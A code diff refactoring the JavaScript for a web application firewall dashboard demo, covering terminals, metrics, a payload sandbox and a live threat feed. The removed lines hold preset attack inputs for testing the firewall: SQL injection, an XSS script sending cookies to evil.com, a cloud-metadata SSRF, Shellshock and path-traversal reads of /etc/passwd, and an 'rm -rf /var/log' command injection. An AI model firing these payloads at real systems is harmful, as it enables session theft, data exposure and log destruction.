@@ -1,86 +1,24 @@
 /**
- * OUTLOOP WAF — Enterprise SOC Dashboard Logic
- * Core controller managing state, real-time events, API client and interactive playground components.
+ * OUTLOOP WAF — SOC dashboard logic
+ *
+ * Connects the page to the shared pieces in terminal.js: `live` holds the
+ * engine statistics, `auth` the admin key, and `fs` the terminals' files.
  */
 
-// ── STATE CONTROLLER ────────────────────────────────────────────────
-const WAF_STATE = {
-  stats: {
-    requestsAnalyzed: 0,
-    blockedRequests: 0,
-    activeRules: 57,
-    blockedIps: 0,
-    uptimeSeconds: 0,
-    rulesByLevel: { critical: 0, high: 0, medium: 0, low: 0, other: 0 }
-  },
-  previousStats: null,
-  threatStream: [],
-  allRules: [],
-  filteredRules: [],
-  adminKeyConfigured: false
-};
+const { api, auth, live, fs, ready, Terminal, THREAT_LOG } = window.Outloop;
+const byId = (id) => document.getElementById(id);
+const pause = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
 
-// Preset Attack Payloads by Category
-const PLAYGROUND_PAYLOADS = {
-  sqli: {
-    payload: "SELECT * FROM users WHERE username = 'admin' AND password = 'or 1=1 --'",
-    headers: {
-      "User-Agent": "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7)",
-      "Accept": "application/json",
-      "Content-Type": "application/json"
-    }
-  },
-  xss: {
-    payload: "<script>fetch('https://evil.com/steal?cookie=' + document.cookie)</script>",
-    headers: {
-      "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64)",
-      "Accept": "text/html",
-      "Referer": "https://google.com"
-    }
-  },
-  ssrf: {
-    payload: "http://169.254.169.254/latest/meta-data/local-hostname",
-    headers: {
-      "User-Agent": "curl/7.88.1",
-      "X-Forwarded-For": "127.0.0.1"
-    }
-  },
-  rce: {
-    payload: "() { :;}; echo `/bin/cat /etc/passwd`",
-    headers: {
-      "User-Agent": "Shellshock-Scanner/1.0",
-      "Accept-Encoding": "gzip"
-    }
-  },
-  lfi: {
-    payload: "../../../../etc/passwd\u0000",
-    headers: {
-      "User-Agent": "Mozilla/5.0",
-      "Accept-Language": "en-US,en;q=0.9"
-    }
-  },
-  path: {
-    payload: "file:///etc/hosts",
-    headers: {
-      "User-Agent": "Wget/1.21.1",
-      "Accept": "*/*"
-    }
-  },
-  cmd: {
-    payload: "admin; rm -rf /var/log/* &",
-    headers: {
-      "User-Agent": "python-requests/2.31.0",
-      "Content-Type": "application/x-www-form-urlencoded"
-    }
-  },
-  clean: {
-    payload: "Search for enterprise cloud security best practices and WAF guidelines.",
-    headers: {
-      "User-Agent": "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36",
-      "Accept": "application/json"
-    }
-  }
-};
+/** Build an element. Text always goes in as text, never as markup. */
+function make(tag, { className, text, style, ...attributes } = {}, children = []) {
+  const node = document.createElement(tag);
+  if (className) node.className = className;
+  if (text !== undefined) node.textContent = text;
+  if (style) node.style.cssText = style;
+  for (const [name, value] of Object.entries(attributes)) node.setAttribute(name, value);
+  node.append(...children);
+  return node;
+}
 
 // ── OPTIONAL ANIMATION ──────────────────────────────────────────────
 // GSAP only decorates the page. If the file is blocked, slow or the visitor
@@ -91,54 +29,31 @@ function canAnimate() {
   return Boolean(window.gsap) && !REDUCED_MOTION.matches;
 }
 
-// ── WAF API WRAPPER CLIENT ──────────────────────────────────────────
-const WAF_API = {
-  getHeaders() {
-    const headers = {
-      'X-Requested-With': 'XMLHttpRequest',
-      'Content-Type': 'application/json'
-    };
-    const key = localStorage.getItem('waf_admin_key');
-    if (key) {
-      headers['X-Admin-Key'] = key;
-    }
-    return headers;
-  },
+function initDashboardAnimations() {
+  if (!canAnimate() || !window.ScrollTrigger) return;
+  gsap.registerPlugin(ScrollTrigger);
 
-  async request(endpoint, options = {}) {
-    const url = endpoint.startsWith('/') ? endpoint : `/api/${endpoint}`;
-    const headers = { ...this.getHeaders(), ...options.headers };
-    
-    try {
-      const response = await fetch(url, { ...options, headers });
-      if (response.status === 401) {
-        // Admin key invalid
-        WAF_API.handleUnauthorized();
-        throw new Error("Unauthorized: Invalid admin key");
+  // Fade and slide in layout elements as they enter viewport
+  gsap.utils.toArray("[data-reveal]").forEach((el) => {
+    gsap.fromTo(el,
+      { opacity: 0, y: 16 },
+      {
+        opacity: 1,
+        y: 0,
+        duration: 0.6,
+        ease: "power2.out",
+        clearProps: "transform",
+        scrollTrigger: { trigger: el, start: "top 90%", once: true }
       }
-      if (!response.ok) {
-        const errData = await response.json().catch(() => ({}));
-        throw new Error(errData.detail || `HTTP Error ${response.status}`);
-      }
-      return await response.json();
-    } catch (err) {
-      console.error(`API Request failed [${url}]:`, err);
-      throw err;
-    }
-  },
-
-  handleUnauthorized() {
-    localStorage.removeItem('waf_admin_key');
-    updateAdminKeyState();
-    logAdminOutput("[AUTH ERROR] Unauthorized request. Admin key cleared from local storage.");
-  }
-};
+    );
+  });
+}
 
 // ── 1. BOOT SEQUENCE ─────────────────────────────────────────────────
 // The boot screen is a CSS animation over a page that is already working, so
 // nothing here waits for it and it ends even if every request below fails.
 function initBootScreen() {
-  const loader = document.getElementById("boot-loader");
+  const loader = byId("boot-loader");
   const root = document.documentElement;
   if (root.classList.contains("booted")) return;
 
@@ -155,16 +70,17 @@ function initBootScreen() {
 }
 
 function setBootStatus(id, ok) {
-  const status = document.getElementById(`boot-status-${id}`);
+  const status = byId(`boot-status-${id}`);
   status.textContent = ok ? "[OK]" : "[FAILED]";
   status.classList.add(ok ? "text-green" : "text-red");
 }
 
 async function runStartupChecks() {
-  const getJson = (url) => fetch(url).then(res => {
-    if (!res.ok) throw new Error(`${url} returned ${res.status}`);
-    return res.json();
-  });
+  const getJson = async (path) => {
+    const { status, data } = await api.json(path);
+    if (status !== 200) throw new Error(`${path} returned ${status}`);
+    return data;
+  };
   const checks = {
     health: async () => {
       const data = await getJson("/api/health");
@@ -172,12 +88,10 @@ async function runStartupChecks() {
     },
     version: async () => {
       const data = await getJson("/api/version");
-      document.getElementById("footer-build").textContent = data.build;
-      document.getElementById("footer-ver").textContent = `v${data.version}`;
+      byId("footer-build").textContent = data.build;
+      byId("footer-ver").textContent = `v${data.version}`;
     },
-    rules: async () => {
-      if (!await syncStatsData()) throw new Error("No engine statistics");
-    },
+    rules: () => live.refresh(),
     connect: initThreatStreamListener
   };
   await Promise.all(Object.entries(checks).map(async ([id, check]) => {
@@ -192,767 +106,487 @@ async function runStartupChecks() {
 }
 
 function pulseBrandMark() {
-  const mark = document.getElementById("brand-mark");
+  const mark = byId("brand-mark");
   if (mark.classList.contains("alert")) return;
   mark.classList.add("alert");
   setTimeout(() => mark.classList.remove("alert"), 800);
 }
 
-// ── 2. LIVE CONSOLE UTILITIES ────────────────────────────────────────
-const heroConsoleBody = document.getElementById("hero-terminal");
-let consoleCommandTyped = false;
+// ── 2. TERMINALS ─────────────────────────────────────────────────────
+const terminals = {};
 
-function typewriteHeroCommand(cmdText, onComplete) {
-  const line = document.createElement("div");
-  line.className = "console-line";
-  line.innerHTML = `<span class="console-prompt-line">root@outloop-waf:~$</span> <span id="typing-cmd"></span>`;
-  heroConsoleBody.appendChild(line);
+function initTerminals() {
+  terminals.hero = new Terminal(byId("hero-terminal"), { name: "hero", label: "Status terminal" });
+  terminals.sandbox = new Terminal(byId("sandbox-terminal"), { name: "sandbox", label: "Payload terminal" });
+  terminals.threats = new Terminal(byId("threat-terminal"), { name: "threats", label: "Threat log terminal" });
+  terminals.admin = new Terminal(byId("admin-terminal"), { name: "admin", label: "Admin terminal" });
 
-  const cmdSpan = document.getElementById("typing-cmd");
-  let idx = 0;
-  const timer = setInterval(() => {
-    if (idx < cmdText.length) {
-      cmdSpan.textContent += cmdText[idx];
-      idx++;
-    } else {
-      clearInterval(timer);
-      cmdSpan.innerHTML += `<span class="console-cursor"></span>`;
-      setTimeout(() => {
-        // remove cursor
-        const cursor = cmdSpan.querySelector(".console-cursor");
-        if (cursor) cursor.remove();
-        if (onComplete) onComplete();
-      }, 500);
-    }
-  }, 40);
+  terminals.hero.run("waf status --live");
+  terminals.sandbox.run("waf inspect");
+  terminals.threats.run(`tail -f ${THREAT_LOG}`, { wait: false });
+  ready.then(() => terminals.admin.print(auth.key
+    ? "Admin key loaded. Try `waf stats`, `waf rules` or `waf blocklist`.\n"
+    : "No admin key. Run `waf login`, or enter the key above.\n", "term-dim"));
 }
 
-function writeToHeroConsole(text, isError = false) {
-  const line = document.createElement("div");
-  line.className = "console-line" + (isError ? " text-red" : "");
-  line.innerHTML = text;
-  heroConsoleBody.appendChild(line);
-  heroConsoleBody.scrollTop = heroConsoleBody.scrollHeight;
-}
+// ── 3. METRICS ───────────────────────────────────────────────────────
+const SYNC_INTERVAL = 15000;
+const samples = [];
+const shownNumbers = {};
 
-function updateHeroConsoleState() {
-  if (!heroConsoleBody) return;
-  
-  if (!consoleCommandTyped) {
-    consoleCommandTyped = true;
-    heroConsoleBody.innerHTML = "";
-    typewriteHeroCommand("waf status --live", () => {
-      writeToHeroConsole("● WAF Core Engine: <span class=\"text-green\">ACTIVE</span>");
-      writeToHeroConsole(`● Active Rules: ${WAF_STATE.stats.activeRules} signatures loaded`);
-      writeToHeroConsole(`● Requests Analyzed: ${WAF_STATE.stats.requestsAnalyzed.toLocaleString()}`);
-      writeToHeroConsole(`● Threats Intercepted: ${WAF_STATE.stats.blockedRequests.toLocaleString()}`);
-      writeToHeroConsole(`● Perimeter Bans: ${WAF_STATE.stats.blockedIps} IPs blocked`);
-      writeToHeroConsole("● Logs stream: connected to SSE feed");
-      writeToHeroConsole("<span class=\"console-prompt-line\">root@outloop-waf:~$</span> <span class=\"console-cursor\"></span>");
+function countTo(id, value) {
+  const el = byId(id);
+  const from = shownNumbers[id] || 0;
+  shownNumbers[id] = value;
+  if (from !== value && canAnimate()) {
+    gsap.to({ value: from }, {
+      value,
+      duration: 1.0,
+      ease: "power2.out",
+      onUpdate() {
+        // A newer value may already be counting
+        if (shownNumbers[id] === value) el.textContent = Math.round(this.targets()[0].value).toLocaleString();
+      }
     });
   } else {
-    // Just append updates
-    const lines = heroConsoleBody.querySelectorAll(".console-line");
-    if (lines.length > 2) {
-      // Find prompt and refresh text below it
-      heroConsoleBody.innerHTML = "";
-      const headerLine = document.createElement("div");
-      headerLine.className = "console-line";
-      headerLine.innerHTML = `<span class="console-prompt-line">root@outloop-waf:~$</span> waf status --live`;
-      heroConsoleBody.appendChild(headerLine);
-      writeToHeroConsole("● WAF Core Engine: <span class=\"text-green\">ACTIVE</span>");
-      writeToHeroConsole(`● Active Rules: ${WAF_STATE.stats.activeRules} signatures loaded`);
-      writeToHeroConsole(`● Requests Analyzed: ${WAF_STATE.stats.requestsAnalyzed.toLocaleString()}`);
-      writeToHeroConsole(`● Threats Intercepted: ${WAF_STATE.stats.blockedRequests.toLocaleString()}`);
-      writeToHeroConsole(`● Perimeter Bans: ${WAF_STATE.stats.blockedIps} IPs blocked`);
-      writeToHeroConsole("● Logs stream: connected to SSE feed");
-      writeToHeroConsole("<span class=\"console-prompt-line\">root@outloop-waf:~$</span> <span class=\"console-cursor\"></span>");
-    }
+    el.textContent = value.toLocaleString();
   }
 }
 
-// ── 3. METRIC COUNT-UP ANIMATION ─────────────────────────────────────
-function animateMetricCounters() {
-  const mapping = [
-    { elId: "stat-req-val", val: WAF_STATE.stats.requestsAnalyzed, prev: WAF_STATE.previousStats?.requestsAnalyzed || 0, deltaElId: "stat-req-delta" },
-    { elId: "stat-blocked-val", val: WAF_STATE.stats.blockedRequests, prev: WAF_STATE.previousStats?.blockedRequests || 0, deltaElId: "stat-blocked-delta" },
-    { elId: "stat-rules-val", val: WAF_STATE.stats.activeRules, prev: WAF_STATE.previousStats?.activeRules || 57, deltaElId: null },
-    { elId: "stat-ips-val", val: WAF_STATE.stats.blockedIps, prev: WAF_STATE.previousStats?.blockedIps || 0, deltaElId: "stat-ips-delta" }
-  ];
+function renderMetrics() {
+  const { stats } = live;
+  countTo("stat-req-val", stats.requests_analyzed);
+  countTo("stat-blocked-val", stats.blocked_requests);
+  countTo("stat-ips-val", stats.blocked_ips);
+  byId("stat-rules-val").textContent = stats.total_rules;
 
-  mapping.forEach(item => {
-    const el = document.getElementById(item.elId);
-    if (!el) return;
+  // Compare with the sample taken about 15 seconds ago, however often we refresh
+  const now = Date.now();
+  samples.push({ time: now, stats });
+  while (samples.length > 1 && now - samples[1].time >= SYNC_INTERVAL - 500) samples.shift();
+  const before = samples[0].stats;
+  for (const [id, field] of [["req", "requests_analyzed"], ["blocked", "blocked_requests"], ["ips", "blocked_ips"]]) {
+    const change = Math.max(0, stats[field] - before[field]);
+    const delta = byId(`stat-${id}-delta`);
+    delta.textContent = `+${change} / last 15s`;
+    delta.classList.toggle("trend-up", change > 0);
+  }
 
-    if (item.prev !== item.val && canAnimate()) {
-      gsap.to({ value: item.prev }, {
-        value: item.val,
-        duration: 1.0,
-        ease: "power2.out",
-        onUpdate: function() {
-          el.textContent = Math.round(this.targets()[0].value).toLocaleString();
-        }
-      });
-    } else {
-      el.textContent = item.val.toLocaleString();
-    }
+  // Bottom status bar
+  byId("sb-req").textContent = String(stats.requests_analyzed).padStart(5, "0");
+  byId("sb-blocked").textContent = String(stats.blocked_requests).padStart(5, "0");
+  byId("sb-rules").textContent = stats.total_rules;
 
-    // Set Delta Indicators
-    if (item.deltaElId) {
-      const deltaEl = document.getElementById(item.deltaElId);
-      if (deltaEl) {
-        const diff = item.val - item.prev;
-        if (diff > 0) {
-          deltaEl.textContent = `+${diff} / last 15s`;
-          deltaEl.className = "metric-footer trend-up";
-        } else {
-          deltaEl.textContent = `+0 / last 15s`;
-          deltaEl.className = "metric-footer";
-        }
-      }
-    }
-  });
-
-  // Update bottom status bar values
-  const sbReq = document.getElementById("sb-req");
-  const sbBlocked = document.getElementById("sb-blocked");
-  const sbRules = document.getElementById("sb-rules");
-  if (sbReq) sbReq.textContent = String(WAF_STATE.stats.requestsAnalyzed).padStart(5, '0');
-  if (sbBlocked) sbBlocked.textContent = String(WAF_STATE.stats.blockedRequests).padStart(5, '0');
-  if (sbRules) sbRules.textContent = WAF_STATE.stats.activeRules;
+  // Severity distribution
+  const levels = ["critical", "high", "medium", "low"];
+  const total = levels.reduce((sum, level) => sum + stats.rules_by_level[level], 0) || 1;
+  for (const level of levels) {
+    const count = stats.rules_by_level[level];
+    byId(`breakdown-val-${level}`).textContent = count;
+    byId(`breakdown-bar-${level}`).style.width = `${(count / total) * 100}%`;
+  }
 }
 
-// ── 4. METRIC SYNC & DATA FETCHING ───────────────────────────────────
-async function syncStatsData() {
-  try {
-    const response = await fetch('/api/health/detailed', {
-      headers: { 'X-Requested-With': 'XMLHttpRequest' }
+function initMetrics() {
+  const indicator = byId("console-status-indicator");
+  live.addEventListener("stats", () => {
+    indicator.classList.remove("danger");
+    renderMetrics();
+  });
+  setInterval(() => {
+    live.refresh().catch((err) => {
+      console.error("Failed to sync metrics:", err);
+      indicator.classList.add("danger");
     });
-    if (!response.ok) throw new Error(`HTTP ${response.status}`);
-    const data = await response.json();
-
-    if (data.components && data.components.waf_engine && data.components.waf_engine.stats) {
-      const stats = data.components.waf_engine.stats;
-      WAF_STATE.previousStats = WAF_STATE.stats ? { ...WAF_STATE.stats } : null;
-
-      WAF_STATE.stats.requestsAnalyzed = stats.requests_analyzed || 0;
-      WAF_STATE.stats.blockedRequests = stats.blocked_requests || 0;
-      WAF_STATE.stats.blockedIps = stats.blocked_ips || 0;
-      WAF_STATE.stats.activeRules = stats.total_rules || 57;
-      WAF_STATE.stats.uptimeSeconds = data.uptime_seconds || 0;
-      WAF_STATE.stats.rulesByLevel = stats.rules_by_level || { critical: 0, high: 0, medium: 0, low: 0, other: 0 };
-
-      animateMetricCounters();
-      updateHeroConsoleState();
-      updateBreakdownProgressBars();
-      return true;
-    }
-  } catch (err) {
-    console.error("Failed to sync metrics:", err);
-    writeToHeroConsole("[SYNC ERROR] Failed to fetch live metrics from backend.", true);
-  }
-  return false;
+  }, SYNC_INTERVAL);
 }
 
-function startMetricSyncTimer() {
-  // Sync every 15 seconds
-  setInterval(syncStatsData, 15000);
-}
+// ── 4. PAYLOAD SANDBOX ───────────────────────────────────────────────
+const TIMELINE_STEPS = ["step-inbound", "step-decoder", "step-match", "step-policy", "step-verdict"];
+let inspection = 0;
 
-function updateBreakdownProgressBars() {
-  const levels = WAF_STATE.stats.rulesByLevel;
-  const crit = levels.critical || 0;
-  const high = levels.high || 0;
-  const med = levels.medium || 0;
-  const low = levels.low || 0;
-  const other = levels.other || 0;
-  
-  const total = crit + high + med + low + other || 1;
+function initSandbox() {
+  const element = byId("sandbox-terminal");
+  const terminal = terminals.sandbox;
+  const counter = byId("sandbox-char-count");
+  const buttons = [...document.querySelectorAll(".preset-tab-btn")];
 
-  const barMap = [
-    { id: "critical", count: crit },
-    { id: "high", count: high },
-    { id: "medium", count: med },
-    { id: "low", count: low },
-    { id: "other", count: other }
-  ];
-
-  barMap.forEach(item => {
-    const valSpan = document.getElementById(`breakdown-val-${item.id}`);
-    const fillBar = document.getElementById(`breakdown-bar-${item.id}`);
-    if (valSpan) valSpan.textContent = item.count;
-    if (fillBar) {
-      const pct = (item.count / total) * 100;
-      fillBar.style.width = `${pct}%`;
-    }
+  element.addEventListener("term:input", (event) => {
+    counter.textContent = `${event.detail.value.length} / ${window.Outloop.MAX_PAYLOAD}`;
   });
-}
+  element.addEventListener("waf:inspect", (event) => showInspection(event.detail));
 
-// ── 5. INTERACTIVE PLAYGROUND & TIMELINE ──────────────────────────────
-let isInspecting = false;
-
-function loadPresetPayload(key) {
-  const preset = PLAYGROUND_PAYLOADS[key];
-  if (!preset) return;
-
-  const inputEl = document.getElementById("sandbox-input");
-  if (!inputEl) return;
-
-  inputEl.value = preset.payload;
-  autoResizeTextarea(inputEl);
-  
-  // Highlight active preset button
-  document.querySelectorAll(".preset-tab-btn").forEach(btn => {
-    btn.classList.remove("active");
+  byId("btn-analyze-sandbox").addEventListener("click", () => {
+    const text = terminal.value;
+    if (terminal.reader && terminal.reader.mode === "inspect" && text.trim()) terminal.submit();
+    else if (text.trim()) terminal.run(text, { mode: "inspect" });
+    terminal.focus();
   });
-  const activeBtn = document.querySelector(`[data-preset="${key}"]`);
-  if (activeBtn) activeBtn.classList.add("active");
 
-  // Run analysis immediately for presets
-  analyzeSandboxPayload();
-}
-
-function autoResizeTextarea(el) {
-  el.style.height = 'auto';
-  el.style.height = el.scrollHeight + 'px';
-}
-
-function updateCharCount(el) {
-  const counter = document.getElementById("sandbox-char-count");
-  if (counter) {
-    counter.textContent = `${el.value.length} / 1000`;
-  }
-}
-
-async function analyzeSandboxPayload() {
-  if (isInspecting) return;
-  const inputEl = document.getElementById("sandbox-input");
-  if (!inputEl) return;
-
-  const payloadText = inputEl.value.trim();
-  if (!payloadText) return;
-
-  isInspecting = true;
-  document.getElementById("btn-analyze-sandbox").disabled = true;
-
-  // Initialize Timeline Nodes (reset to normal)
-  resetTimelineVisuals();
-  setTimelineStepState("step-inbound", "active");
-
-  const activeTabKey = document.querySelector(".preset-tab-btn.active")?.getAttribute("data-preset") || "custom";
-  const customHeaders = PLAYGROUND_PAYLOADS[activeTabKey]?.headers || {
-    "User-Agent": navigator.userAgent,
-    "Accept": "*/*"
-  };
-
-  // Populate Request Panel immediately
-  const reqConsole = document.getElementById("inspector-request-pane");
-  let reqHeaderLines = `GET /api/secure/test?payload=${encodeURIComponent(payloadText.substring(0,60))} HTTP/1.1\n`;
-  reqHeaderLines += `Host: outloop-waf.internal\n`;
-  Object.entries(customHeaders).forEach(([k, v]) => {
-    reqHeaderLines += `${k}: ${v}\n`;
-  });
-  reqConsole.textContent = reqHeaderLines;
-
-  // Clear details
-  document.getElementById("inspector-verdict-pane").innerHTML = `<div class="inspector-label-row">Loading pipeline audit logs...</div>`;
-
-  try {
-    // Step 2: Decoder Layer
-    await new Promise(r => setTimeout(r, 450));
-    setTimelineStepState("step-inbound", "passed");
-    setTimelineStepState("step-decoder", "active");
-    
-    // Perform actual API inspection
-    const response = await fetch(`/api/secure/test?payload=${encodeURIComponent(payloadText)}`, {
-      method: 'GET',
-      headers: {
-        'X-Requested-With': 'XMLHttpRequest',
-        ...customHeaders
-      }
+  const payloads = fetch(document.querySelector('meta[name="sandbox-payloads"]').content).then((res) => res.json());
+  payloads.catch((err) => console.error("Sandbox payloads did not load:", err));
+  for (const button of buttons) {
+    button.addEventListener("click", async () => {
+      const preset = (await payloads).find(({ key }) => key === button.dataset.preset);
+      buttons.forEach((other) => other.classList.toggle("active", other === button));
+      terminal.run(preset.payload, { mode: "inspect" });
     });
+  }
+}
 
-    const isBlocked = (response.status === 403);
-    const data = await response.json();
+function setTimelineStep(id, state) {
+  byId(id).className = `timeline-step ${state}`.trim();
+}
 
-    // Step 3: Match Engine
-    await new Promise(r => setTimeout(r, 450));
-    setTimelineStepState("step-decoder", "passed");
-    setTimelineStepState("step-match", "active");
+const detailRow = (label, value, className = "") => make("div", { className: "inspector-label-row" }, [
+  make("span", { className: "inspector-label", text: `${label}:` }),
+  make("span", { className: `inspector-val ${className}`.trim(), text: value })
+]);
 
-    // Step 4: Policy Layer
-    await new Promise(r => setTimeout(r, 450));
-    setTimelineStepState("step-match", "passed");
-    setTimelineStepState("step-policy", "active");
+/** Walk the pipeline graphic through one inspection and list what the API answered. */
+async function showInspection({ payload, request }) {
+  const run = ++inspection;
+  const current = () => run === inspection;
+  const verdictPane = byId("inspector-verdict-pane");
 
-    // Step 5: Verdict Layer
-    await new Promise(r => setTimeout(r, 450));
-    setTimelineStepState("step-policy", "passed");
-    setTimelineStepState("step-verdict", isBlocked ? "blocked" : "passed");
+  TIMELINE_STEPS.forEach((id) => setTimelineStep(id, ""));
+  setTimelineStep("step-inbound", "active");
+  byId("inspector-request-pane").textContent =
+    `GET /api/secure/test?payload=${encodeURIComponent(payload)}\nHost: ${location.host}\nAccept: */*\nX-Requested-With: XMLHttpRequest`;
+  verdictPane.replaceChildren(make("div", { className: "inspector-label-row", text: "Waiting for the verdict..." }));
 
-    // Display Verdict Details
-    const verdictConsole = document.getElementById("inspector-verdict-pane");
-    if (isBlocked) {
-      // Build detailed violations log
-      let auditLog = `<div class="inspector-label-row"><span class="inspector-label">Verdict:</span><span class="inspector-val text-red font-mono" style="font-weight:600;">BLOCKED (403)</span></div>`;
-      auditLog += `<div class="inspector-label-row"><span class="inspector-label">Request ID:</span><span class="inspector-val">${data.request_id || "REQ-UNKNOWN"}</span></div>`;
-      auditLog += `<div class="inspector-label-row"><span class="inspector-label">Client IP:</span><span class="inspector-val">${data.client_ip || "unknown"}</span></div>`;
-      
-      if (data.violations && data.violations.length > 0) {
-        auditLog += `<div class="preset-group-title" style="margin-top:var(--space-3)">Triggered Signatures</div>`;
-        data.violations.forEach(v => {
-          auditLog += `
-            <div style="border-left:2px solid var(--color-red); padding-left:var(--space-2); margin-top:var(--space-2)">
-              <div class="inspector-label-row"><span class="inspector-label">Rule ID:</span><span class="inspector-val text-blue">${escapeHtml(v.rule_id)}</span></div>
-              <div class="inspector-label-row"><span class="inspector-label">Rule Name:</span><span class="inspector-val">${escapeHtml(v.rule_name)}</span></div>
-              <div class="inspector-label-row"><span class="inspector-label">Severity:</span><span class="badge ${getLevelBadgeClass(v.threat_level)}">${v.threat_level}</span></div>
-              <div class="inspector-label-row"><span class="inspector-label">Match:</span><span class="inspector-val font-mono" style="color:var(--gray-400)">${escapeHtml(v.matched_content)}</span></div>
-            </div>
-          `;
-        });
-      } else {
-        auditLog += `<div class="inspector-label-row"><span class="inspector-label">Reason:</span><span class="inspector-val">Perimeter filter blocked request</span></div>`;
-      }
-      verdictConsole.innerHTML = auditLog;
-    } else {
-      // Clean request details
-      let auditLog = `<div class="inspector-label-row"><span class="inspector-label">Verdict:</span><span class="inspector-val text-green font-mono" style="font-weight:600;">ALLOWED (200)</span></div>`;
-      auditLog += `<div class="inspector-label-row"><span class="inspector-label">Request ID:</span><span class="inspector-val">${data.waf_request_id || "REQ-UNKNOWN"}</span></div>`;
-      auditLog += `<div class="inspector-label-row"><span class="inspector-label">Mitigation:</span><span class="inspector-val">None. Payload resolved clean.</span></div>`;
-      auditLog += `<div class="inspector-label-row" style="margin-top:var(--space-4); color:var(--gray-400)">FastAPI routes executed correctly. Protection verified at edge proxy middleware.</div>`;
-      verdictConsole.innerHTML = auditLog;
-    }
-
-    // Force metric refresh
-    syncStatsData();
-
+  let result;
+  try {
+    result = await request;
   } catch (err) {
-    setTimelineStepState("step-verdict", "blocked");
-    const verdictConsole = document.getElementById("inspector-verdict-pane");
-    verdictConsole.innerHTML = `<span class="text-orange">[PIPELINE ERROR] Connection failed: ${err.message}</span>`;
-  } finally {
-    isInspecting = false;
-    document.getElementById("btn-analyze-sandbox").disabled = false;
+    if (!current()) return;
+    setTimelineStep("step-inbound", "blocked");
+    verdictPane.replaceChildren(make("span", { className: "text-orange", text: "No answer from the API." }));
+    return;
   }
-}
-
-function resetTimelineVisuals() {
-  const steps = ["step-inbound", "step-decoder", "step-match", "step-policy", "step-verdict"];
-  steps.forEach(id => {
-    const el = document.getElementById(id);
-    if (el) {
-      el.className = "timeline-step";
-    }
-  });
-}
-
-function setTimelineStepState(stepId, state) {
-  const el = document.getElementById(stepId);
-  if (!el) return;
-
-  el.className = "timeline-step";
-  if (state === "active") {
-    el.classList.add("active");
-  } else if (state === "passed") {
-    el.classList.add("passed");
-  } else if (state === "blocked") {
-    el.classList.add("blocked");
+  const { status, headers, data } = result;
+  const limited = status === 429;
+  // A rate-limited request is refused on arrival and never reaches the decoder
+  const steps = limited ? TIMELINE_STEPS.slice(0, 1) : TIMELINE_STEPS;
+  for (const [index, id] of steps.entries()) {
+    if (!current()) return;
+    setTimelineStep(id, "active");
+    if (!REDUCED_MOTION.matches) await pause(280);
+    if (!current()) return;
+    const last = index === steps.length - 1;
+    setTimelineStep(id, last && status !== 200 ? "blocked" : "passed");
   }
+
+  const rows = [];
+  if (status === 200) {
+    rows.push(
+      detailRow("Verdict", "ALLOWED (200)", "text-green inspector-verdict"),
+      detailRow("Request ID", headers.get("X-WAF-Request-ID") || "unknown"),
+      detailRow("Mitigation", "None. No rule matched."),
+      make("div", { className: "inspector-note", text: "The request reached the FastAPI route." })
+    );
+  } else if (status === 403) {
+    rows.push(
+      detailRow("Verdict", "BLOCKED (403)", "text-red inspector-verdict"),
+      detailRow("Request ID", data.request_id),
+      detailRow("Client IP", data.client_ip || "unknown"),
+      make("div", { className: "preset-group-title", text: "Triggered Signatures" }),
+      ...(data.violations || []).map((violation) => make("div", { className: "inspector-violation" }, [
+        detailRow("Rule ID", violation.rule_id, "text-blue"),
+        detailRow("Rule Name", violation.rule_name),
+        make("div", { className: "inspector-label-row" }, [
+          make("span", { className: "inspector-label", text: "Severity:" }),
+          make("span", { className: `badge ${levelBadge(violation.threat_level)}`, text: violation.threat_level })
+        ]),
+        detailRow("Match", violation.matched_content)
+      ]))
+    );
+  } else {
+    rows.push(
+      detailRow("Verdict", limited ? "RATE LIMITED (429)" : `HTTP ${status}`, "text-orange inspector-verdict"),
+      make("div", { className: "inspector-note", text: limited ? "Too many requests from this address. Wait a minute." : "Unexpected answer from the API." })
+    );
+  }
+  verdictPane.replaceChildren(...rows);
+  live.refresh().catch(() => {});
 }
 
-// ── 6. REAL-TIME THREAT FEEDS (SSE) ──────────────────────────────────
+// ── 5. REAL-TIME THREAT FEED (SSE) ───────────────────────────────────
 let threatStreamSource = null;
 let streamReconnectDelay = 1000;
 let lastStreamActivity = Date.now();
 let streamPulseChecker = null;
 
 function initThreatStreamListener() {
-  if (threatStreamSource) {
-    threatStreamSource.close();
-  }
+  if (threatStreamSource) threatStreamSource.close();
 
-  threatStreamSource = new EventSource('/api/events/threats');
+  const source = new EventSource("/api/events/threats");
+  threatStreamSource = source;
 
-  threatStreamSource.onopen = () => {
+  source.onopen = () => {
     streamReconnectDelay = 1000;
     lastStreamActivity = Date.now();
-    logThreatStreamSystemMessage("CONNECTED", "SOC console connection established. Live stream active.");
+    live.setStream(true);
+    showStreamStatus("CONNECTED", "SOC console connection established. Live stream active.");
   };
 
-  threatStreamSource.onerror = (err) => {
-    logThreatStreamSystemMessage("DISCONNECTED", `SSE connection disconnected. Reconnecting in ${streamReconnectDelay/1000}s...`, true);
-    threatStreamSource.close();
+  source.onerror = () => {
+    if (source !== threatStreamSource) return;
+    live.setStream(false);
+    showStreamStatus("DISCONNECTED", `SSE connection disconnected. Reconnecting in ${streamReconnectDelay / 1000}s...`, true);
+    source.close();
     setTimeout(initThreatStreamListener, streamReconnectDelay);
     streamReconnectDelay = Math.min(streamReconnectDelay * 2, 30000);
   };
 
-  threatStreamSource.onmessage = (event) => {
+  source.onmessage = (event) => {
     lastStreamActivity = Date.now();
-    let data;
-    try {
-      data = JSON.parse(event.data);
-    } catch (e) {
-      return;
-    }
-
-    if (data.type === 'connected') return;
-
-    appendLiveThreatLog(data);
+    const data = JSON.parse(event.data);
+    if (data.type !== "threat") return;
+    appendThreatRow(data);
+    fs.log([
+      data.timestamp, data.threat_level.toUpperCase(), data.rule_id, data.client_ip, data.method, data.path, `"${data.rule_name}"`
+    ].join(" "));
     pulseBrandMark();
   };
 
   // The server pings every 30 seconds so that a quiet stream is not mistaken for a dead one
-  threatStreamSource.addEventListener('ping', () => {
+  source.addEventListener("ping", () => {
     lastStreamActivity = Date.now();
   });
 
-  // Watch for silent periods (if stream hangs)
   if (!streamPulseChecker) {
     streamPulseChecker = setInterval(() => {
       if (Date.now() - lastStreamActivity > 45000) {
-        // Heartbeat timeout - reconnect
         console.warn("Threat stream heartbeat timeout. Re-establishing connection.");
+        lastStreamActivity = Date.now();
         initThreatStreamListener();
       }
